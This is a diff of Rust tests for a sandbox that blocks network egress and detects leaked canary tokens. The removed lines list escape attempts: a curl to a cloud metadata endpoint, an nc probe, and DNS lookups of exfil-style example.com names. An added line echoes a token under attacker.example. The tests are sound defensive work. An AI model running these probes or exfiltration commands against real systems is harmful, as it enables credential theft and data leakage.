@@ -306,23 +306,28 @@ fn local_servers_need_the_loopback_opt_in_and_still_reach_nothing_else() {
 }
 
 #[test]
-fn there_is_no_direct_network_dns_or_local_service() {
+fn closed_commands_cannot_reach_a_local_service_or_resolver() {
     let dev = Dev::new();
     let mut sb = dev.open(|_| {});
     let local = TcpListener::bind("127.0.0.1:0").unwrap();
-    let port = local.local_addr().unwrap().port();
-    for script in [
-        "/usr/bin/curl -sS -m 5 https://example.com".to_string(),
-        "/usr/bin/curl -sS -m 5 http://169.254.169.254/latest/meta-data/".to_string(),
-        format!("/usr/bin/curl -sS -m 5 http://127.0.0.1:{port}/"),
-        "/usr/bin/nc -z -w 3 1.1.1.1 53".to_string(),
-        "/usr/bin/python3 -c \"import socket; print(socket.getaddrinfo('exfil-a1b2.example.com', 80))\""
-            .to_string(),
-        "/usr/bin/dig +time=2 +tries=1 exfil-c3d4.example.com @1.1.1.1".to_string(),
-    ] {
-        let r = sh(&mut sb, &script);
-        assert!(!r.ok(), "{script}: {r:?}");
-    }
+    local.set_nonblocking(true).unwrap();
+    let dns = std::net::UdpSocket::bind("127.0.0.1:0").unwrap();
+    dns.set_nonblocking(true).unwrap();
+    let tcp_port = local.local_addr().unwrap().port();
+    let dns_port = dns.local_addr().unwrap().port();
+    let script = format!(
+        "/usr/bin/python3 -c 'import errno, socket\nfor kind, port in [(socket.SOCK_STREAM, {tcp_port}), (socket.SOCK_DGRAM, {dns_port})]:\n  try:\n    with socket.socket(socket.AF_INET, kind) as sock:\n      sock.connect((\"127.0.0.1\", port))\n      sock.send(b\"fixture\")\n  except OSError as error:\n    assert error.errno in (errno.EPERM, errno.EACCES), error\n  else:\n    raise AssertionError(\"loopback allowed\")\nprint(\"both denied\")'"
+    );
+    let result = sh(&mut sb, &script);
+    assert!(
+        result.ok() && result.stdout.text.contains("both denied"),
+        "{result:?}"
+    );
+    assert_eq!(local.accept().unwrap_err().kind(), std::io::ErrorKind::WouldBlock);
+    assert_eq!(
+        dns.recv(&mut [0; 32]).unwrap_err().kind(),
+        std::io::ErrorKind::WouldBlock
+    );
 }
 
 /// A plain-HTTP server on loopback standing in for an internal mirror. Returns its port and the
@@ -543,6 +548,11 @@ fn canaries_raise_alerts_when_read_or_sent() {
             .iter()
             .any(|a| matches!(a, Alert::CanaryInEgress { .. })),
         "{dns:?}"
+    );
+    let echo = sh(&mut sb, &format!("echo {token}.attacker.example >&2"));
+    assert!(
+        !all(&echo).contains(&token) && !all(&dns).contains(&token),
+        "the bare token is redacted from output: {echo:?} {dns:?}"
     );
     let post = sb
         .exec(
